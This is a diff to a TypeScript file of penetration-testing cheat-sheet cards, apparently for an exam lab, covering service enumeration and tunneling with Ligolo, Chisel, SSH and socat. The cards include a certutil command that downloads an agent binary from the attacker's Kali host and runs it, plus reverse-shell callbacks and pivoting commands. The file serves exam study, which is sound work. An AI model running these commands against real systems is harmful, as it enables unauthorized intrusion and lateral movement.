@@ -5,7 +5,7 @@ export const COVER: Technique[] = [
     id: "svc-oracle",
     section: "Services",
     title: "Oracle",
-    look: "1521 from Kali. sqlplus is often not installed. If which prints nothing, the nmap version is the whole check. One default login. Then leave.",
+    look: "1521 from Kali. sqlplus is often not installed. If which prints nothing, the nmap version is the whole check. One default login. Then leave. A finding is Connected to Oracle, or a banner for a version you already know how to talk to, plus a password you could read. which sqlplus empty, or ORA-01017, is noise. The default was wrong. Do not hydra Oracle and do not spend the hour installing a client.",
     cmd: `# FIRST
 nmap -Pn -sV -p 1521 <ip>
 which sqlplus
@@ -26,7 +26,7 @@ SELECT username FROM all_users;
     id: "svc-https",
     section: "Services",
     title: "HTTPS",
-    look: "443 is the same application as 80 until the certificate or the vhost says otherwise. TLS is not the bug. The first check is the certificate name, then the same HTTP cards.",
+    look: "443 is the same application as 80 until the certificate or the vhost says otherwise. TLS is not the bug. The first check is the certificate name, then the same HTTP cards. A finding is a hostname in the certificate, or a path that does not exist on port 80. The same default page as port 80 and a certificate with no useful name is one app. That is noise. Do not run a TLS scanner and call that the assessment.",
     cmd: `# FIRST
 curl -kI https://<ip>/
 openssl s_client -connect <ip>:443 </dev/null 2>/dev/null | openssl x509 -noout -subject -ext subjectAltName
@@ -36,7 +36,8 @@ curl -kI https://app.exam.local/
 gobuster dir -k -u https://app.exam.local/ -w /usr/share/wordlists/dirb/common.txt -q
 # USE IT
 # same Web section as HTTP: one parameter, then LFI, SQLi, upload, command, SSTI
-# a different title on 443 than on 80 means a second app. Enumerate it. Do not assume it is a redirect.`,
+# a different title on 443 than on 80 means a second app. Enumerate it. Do not assume it is a redirect.
+curl -skI https://<ip>/ | head`,
     alive: "A hostname in the certificate, or a path that does not exist on port 80.",
     dead: "The same default page as port 80 and a certificate with no useful name. One app. Leave 443.",
     next: "Web section, starting at identify. Do not run a TLS scanner and call that the assessment.",
@@ -45,7 +46,7 @@ gobuster dir -k -u https://app.exam.local/ -w /usr/share/wordlists/dirb/common.t
     id: "svc-netbios",
     section: "Services",
     title: "NetBIOS",
-    look: "137/udp and 139/tcp. The first check is the computer name and whether this is WORKGROUP or a domain. NetBIOS does not give you a shell. It gives you the name you then use on SMB.",
+    look: "137/udp and 139/tcp. The first check is the computer name and whether this is WORKGROUP or a domain. NetBIOS does not give you a shell. It gives you the name you then use on SMB. A finding is a computer name, a workgroup or a domain, and at least one username. Timeout on 137 and 139 closed is noise for NetBIOS. SMB on 445 can still exist. Go to the SMB card. Do not spray the names.",
     cmd: `# FIRST
 nbtscan <ip>
 nmblookup -A <ip>
@@ -58,14 +59,14 @@ nxc smb <ip> -u '' -p '' --users
 # WORKGROUP means local users and local shares only
 # names from the list go into the SMB card. They are not a wordlist today.`,
     alive: "A computer name, a workgroup or domain, and at least one username.",
-    dead: "Timeout on 137 and 139 closed. SMB on 445 can still exist. Go to the SMB card.",
+    dead: "Timeout on 137 and 139 closed. SMB on 445 can still exist. Go to the SMB card. NetBIOS did not answer.",
     next: "SMB shares with the names you just got. Do not spray them.",
   },
   {
     id: "svc-ntp",
     section: "Services",
     title: "NTP",
-    look: "UDP 123. The first check is whether it answers, then whether monlist leaks client addresses. This is not a shell. It is a list of machines that talked to this clock.",
+    look: "UDP 123. The first check is whether it answers, then whether monlist leaks client addresses. This is not a shell. It is a list of machines that talked to this clock. A finding is a version line or a short list of internal client IPs. Timeout, or monlist restricted, is noise. There is no NTP exploit to look for. An address on the internet does not get a folder. Scan the internal clients you did not already have, then come back.",
     cmd: `# FIRST
 sudo nmap -Pn -sU -p 123 --script ntp-info <ip>
 ntpq -c readvar <ip>
@@ -77,14 +78,14 @@ ntpq -c monlist <ip>
 # addresses in the monlist that sit inside the exam range get a folder and a scan
 # an address on the internet does not`,
     alive: "A version line, or a short list of internal client IPs.",
-    dead: "Timeout, or monlist says the command is restricted. Stop. Do not look for an NTP exploit.",
+    dead: "Timeout, or monlist says the command is restricted. Stop. Do not look for an NTP exploit. Do not search for an NTP bug.",
     next: "Scan the internal clients you did not already have. Then come back to the host you were on.",
   },
   {
     id: "svc-rlogin",
     section: "Services",
     title: "rlogin, rsh, rexec",
-    look: "512 rexec, 513 rlogin, 514 rsh. The first check is a user you already have, or a .rhosts file you can already read. These are not a password attack. If your notes say rlc, this is that card.",
+    look: "512 rexec, 513 rlogin, 514 rsh. The first check is a user you already have, or a .rhosts file you can already read. These are not a password attack. If your notes say rlc, this is that card. A finding is a shell with no password because the host trusts the name you used. Connection refused, or a password you do not have, is noise. Do not hydra rlogin. The bug is a trust file you can already read, usually from NFS. .rhosts or hosts.equiv with + + is the line that matters.",
     cmd: `# FIRST. Does anything answer?
 nc -nv <ip> 513
 nc -nv <ip> 512
@@ -105,7 +106,7 @@ rlogin -l <user> <ip>`,
     id: "tun-which",
     section: "Tunneling",
     title: "Which tunnel",
-    look: "You already proved there is a second network or a port on 127.0.0.1. Pick one tool and one direction. Do not start Ligolo and Chisel and SSH at the same time.",
+    look: "You already proved there is a second network or a port on 127.0.0.1. Pick one tool and one direction. Do not start Ligolo and Chisel and SSH at the same time. Three agents because the first did not connect in ten seconds is noise. Read the failure card. SSH if you already have SSH. Ligolo for a subnet. Chisel for one port or SOCKS. If curl to Kali hangs, nothing you upload can dial out.",
     cmd: `# Direction first
 # Kali must reach their port: ssh -L, or Chisel R:port, or Ligolo plus a route
 # They must reach a port on Kali: ssh -R, or Ligolo listener_add
@@ -128,7 +129,7 @@ rlogin -l <user> <ip>`,
     id: "tun-ligolo-agent",
     section: "Tunneling",
     title: "Ligolo agent, both OS",
-    look: "The proxy is already listening on Kali. The agent is a release binary, the same OS and arch as the target. A 441-byte file is the GitHub page.",
+    look: "The proxy is already listening on Kali. The agent is a release binary, the same OS and arch as the target. A 441-byte file is the GitHub page. A finding is the agent joined and start says the interface is up. connection refused means the proxy is down. timeout means the target cannot see Kali. i/o timeout after start means you routed too early. GLIBC or not a valid Win32 means the wrong binary. Do not add the route before start.",
     cmd: `# Kali, the files are the release assets you already downloaded
 python3 -m http.server 80
 file agent agent.exe
@@ -141,16 +142,17 @@ certutil -urlcache -split -f http://<KALI>/agent.exe C:\\Users\\Public\\agent.ex
 C:\\Users\\Public\\agent.exe -connect <KALI>:11601 -ignore-cert
 # proxy console, not bash
 session
-start`,
+start
+ls -l agent agent.exe`,
     alive: "Agent joined from that host, and start says the tunnel interface is up.",
-    dead: "connection refused: the proxy is not listening, or the port is wrong. timeout: the target cannot see <KALI>. i/o timeout after start: you added the route before start. GLIBC or 'not a valid Win32' means the wrong binary.",
+    dead: "connection refused: the proxy is not listening, or the port is wrong. timeout: the target cannot see <KALI>. i/o timeout after start: you added the route before start. GLIBC or 'not a valid Win32' means the wrong binary. Fix that cause.",
     next: "Add the route, then nmap the new subnet with no proxychains.",
   },
   {
     id: "tun-ligolo-back",
     section: "Tunneling",
     title: "Ligolo callback",
-    look: "The internal host cannot reach your Kali IP. Penelope stays on Kali. listener_add opens a port on the agent and carries the connection back to that Penelope.",
+    look: "The internal host cannot reach your Kali IP. Penelope stays on Kali. listener_add opens a port on the agent and carries the connection back to that Penelope. A finding is listener_list showing the port and a callback in Penelope when the payload points at the pivot. A payload pointed at your VPN address is noise. The internal host has no route there. 443 already being a web server on the pivot is noise. Pick another port on both sides.",
     cmd: `# Penelope is already on Kali 443
 # proxy console, after start
 listener_add --addr 0.0.0.0:443 --to 127.0.0.1:443 --tcp
@@ -163,14 +165,14 @@ listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
 # second agent
 ./agent -connect <PIVOT>:11601 -ignore-cert`,
     alive: "listener_list shows the port, and a callback lands in Penelope when the payload points at the pivot.",
-    dead: "The payload pointed at your VPN address. The internal host has no route there. Point it at the pivot. Or 443 on the pivot is already a web server. Pick another port on both sides.",
+    dead: "The payload pointed at your VPN address. The internal host has no route there. Point it at the pivot. Or 443 on the pivot is already a web server. Pick another port on both sides. You aimed at Kali, or the port was taken.",
     next: "The new shell is a new host. Full methodology. Add a route for the second subnet before you scan it.",
   },
   {
     id: "tun-chisel-win",
     section: "Tunneling",
     title: "Chisel on Windows",
-    look: "Same reverse server as the Linux card. The client is chisel.exe, 64-bit if systeminfo says x64. You still need the target to be able to reach Kali.",
+    look: "Same reverse server as the Linux card. The client is chisel.exe, 64-bit if systeminfo says x64. You still need the target to be able to reach Kali. A finding is a server session and either 127.0.0.1:8081 answering or nxc through proxychains printing [+]. A 441-byte exe is noise. connection refused means nothing is on 8000. A timeout is routing, not a broken chisel. A /24 is Ligolo. nmap through SOCKS is -sT.",
     cmd: `# Kali
 chisel server -p 8000 --reverse
 python3 -m http.server 80
@@ -183,14 +185,14 @@ C:\\Users\\Public\\chisel.exe client <KALI>:8000 R:8081:127.0.0.1:80
 # socks5 127.0.0.1 1080
 proxychains -q nxc smb <internal> -u <user> -p '<pass>'`,
     alive: "The server prints a session, and either 127.0.0.1:8081 answers or nxc through proxychains prints [+].",
-    dead: "The exe is 441 bytes, or 'connect: connection refused' because nothing is on 8000. A timeout is routing, not a broken chisel.",
+    dead: "The exe is 441 bytes, or 'connect: connection refused' because nothing is on 8000. A timeout is routing, not a broken chisel. The exe is tiny or the server is down. Fix the download or start the server.",
     next: "Service cards through the proxy, with -sT if you nmap. Ligolo instead if you are about to scan a /24.",
   },
   {
     id: "tun-ssh-r",
     section: "Tunneling",
     title: "SSH remote forward",
-    look: "You have SSH on the pivot, and a host behind it must connect outbound to you. -R is the opposite of -L. -L brings their port to you. -R takes your port to them.",
+    look: "You have SSH on the pivot, and a host behind it must connect outbound to you. -R is the opposite of -L. -L brings their port to you. -R takes your port to them. A finding is 4444 listening on the pivot and a payload aimed at the pivot landing in Penelope. 4444 not listening means the SSH session died or sshd refused the bind. That is noise. Use 127.0.0.1 on the pivot and connect from the pivot itself, or switch to Ligolo. Do not also start Chisel.",
     cmd: `# -N does not open a shell. Leave this terminal running.
 # Kali 443 (Penelope) becomes the pivot's port 4444
 ssh -N -R 127.0.0.1:4444:127.0.0.1:443 <user>@<pivot>
@@ -199,16 +201,17 @@ ssh -N -R 127.0.0.1:4444:127.0.0.1:443 <user>@<pivot>
 # if the listener must be on every interface of the pivot, sshd needs GatewayPorts
 ssh -N -R 0.0.0.0:4444:127.0.0.1:443 <user>@<pivot>
 # check, on the pivot
-ss -tlnp | grep 4444`,
+ss -tlnp | grep 4444
+ss -tlnp | grep <port>`,
     alive: "ss on the pivot shows 4444 listening, and a payload aimed at the pivot lands in Penelope.",
-    dead: "4444 is not listening: the SSH session died, or sshd refused the remote bind. Use 127.0.0.1 on the pivot and connect from the pivot itself, or switch to Ligolo listener_add.",
+    dead: "4444 is not listening: the SSH session died, or sshd refused the remote bind. Use 127.0.0.1 on the pivot and connect from the pivot itself, or switch to Ligolo listener_add. Do not start a second tunnel tool until you know why sshd refused it.",
     next: "One callback. Do not also start Chisel.",
   },
   {
     id: "tun-socat",
     section: "Tunneling",
     title: "One port, no agent",
-    look: "You need a single TCP port and the pivot can reach both sides. socat or netsh. Do not build a SOCKS proxy for one website.",
+    look: "You need a single TCP port and the pivot can reach both sides. socat or netsh. Do not build a SOCKS proxy for one website. A finding is curl to the pivot showing the internal site, or the internal host reaching Kali. socat missing, and you cannot apt, is noise. Use SSH -L or Chisel. netsh access denied means you are not admin. Do not install a package on the exam box.",
     cmd: `# pivot can see Kali and the internal host
 # Linux pivot. Internal clients hit the pivot on 8080 and land on Kali 80.
 socat TCP-LISTEN:8080,fork,reuseaddr TCP:<KALI>:80
@@ -221,14 +224,14 @@ curl http://<pivot>:8080/
 netsh interface portproxy add v4tov4 listenaddress=0.0.0.0 listenport=8080 connectaddress=<internal> connectport=80
 netsh interface portproxy show all`,
     alive: "curl to the pivot shows the internal site, or the internal host reaches a listener on Kali.",
-    dead: "socat is not installed and apt cannot run. Use SSH -L or Chisel. netsh access denied means you are not admin. Do not install a package on the exam box if a binary you already have will do it.",
+    dead: "socat is not installed and apt cannot run. Use SSH -L or Chisel. netsh access denied means you are not admin. Do not install a package on the exam box if a binary you already have will do it. Switch to a tunnel you already have.",
     next: "Enumerate that one service. Tear the forward down when the host is done.",
   },
   {
     id: "tun-fail",
     section: "Tunneling",
     title: "When the tunnel is dead",
-    look: "Seven failures. Each one has a cause. None of them is 'try a different exploit'.",
+    look: "Seven failures. Each one has a cause. None of them is 'try a different exploit'. A finding is the one failure you actually have, fixed, and the session staying up. Re-uploading the agent when the target still cannot see Kali is noise. The network did not change. -sS through SOCKS lies. Do not route 127.0.0.0/8.",
     cmd: `# 1 timeout from the agent to Kali
 #    the target has no route to your VPN IP. Prove it: curl -m 3 http://<KALI>/
 #    if that hangs, the agent will hang. Use a listener on the pivot instead.
@@ -250,7 +253,7 @@ file agent chisel
 #    SOCKS to 127.0.0.1 is you. Chisel uses R:port:127.0.0.1:port.
 #    Ligolo uses 240.0.0.1 after start. Do not route 127.0.0.0/8.`,
     alive: "The one failure you actually have is fixed and the session stays up.",
-    dead: "You are on failure 1 and you keep re-uploading the agent. The network did not change.",
+    dead: "You are on failure 1 and you keep re-uploading the agent. The network did not change. You are repeating an upload against a host that cannot route to you.",
     next: "Back to the host you can already reach. Finish it before you invent a second pivot.",
   },
 ];
